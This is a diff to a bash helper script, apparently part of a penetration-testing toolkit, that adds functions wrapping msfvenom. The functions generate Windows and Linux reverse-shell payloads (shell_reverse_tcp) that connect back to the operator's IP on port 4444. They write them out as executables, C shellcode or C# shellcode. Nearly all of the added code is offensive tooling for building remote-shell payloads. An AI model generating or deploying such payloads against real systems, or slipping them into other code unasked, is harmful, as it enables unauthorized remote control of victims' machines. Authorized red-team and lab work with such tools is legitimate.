@@ -38,3 +38,45 @@ start_msfconsole_rcfile() {
         sudo msfconsole -r $metasploit_rc_file
     fi
 }
+
+prepare_msfvenom() {
+    if [[ -z $host_port ]]; then
+        host_port=4444  # Default reverse shell port
+    fi
+    if [[ -z $host_ip ]]; then
+        host_ip=$(get_host_ip)
+    fi
+    if [[ -z $payload_output ]]; then
+        payload_output="shellcode.txt"
+        echo "Output file not specified. Using default: $payload_output"
+    fi    
+    if [[ -z $payload_platform ]]; then
+        payload_platform="windows"
+        echo "Payload platform not specified. Using default: $payload_platform"
+    fi
+    if [[ $payload_platform == "windows" ]] && [[ -z $payload_type ]]; then
+        payload_type="windows/x64/shell_reverse_tcp"
+    fi
+    if [[ $payload_platform == "windows" ]] && [[ -z $payload_format ]]; then
+        payload_format=exe
+        echo "Payload format not specified. Using default: $payload_format"
+    fi    
+    if [[ $payload_platform == "linux" ]] && [[ -z $payload_type ]]; then
+        payload_type="linux/x64/shell_reverse_tcp"
+    fi
+    if [[ $payload_platform == "linux" ]] && [[ -z $payload_format ]]; then
+        payload_format=c
+        echo "Payload format not specified. Using default: $payload_format"
+    fi
+}
+
+generate_msfvenom_payload() {
+    prepare_msfvenom
+    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f $payload_format -o $payload_output >> $trail_log
+}
+
+create_msfvenom_csharp() {
+    payload_format="csharp"
+    payload_output="shellcode.cs"
+    generate_msfvenom_payload
+}
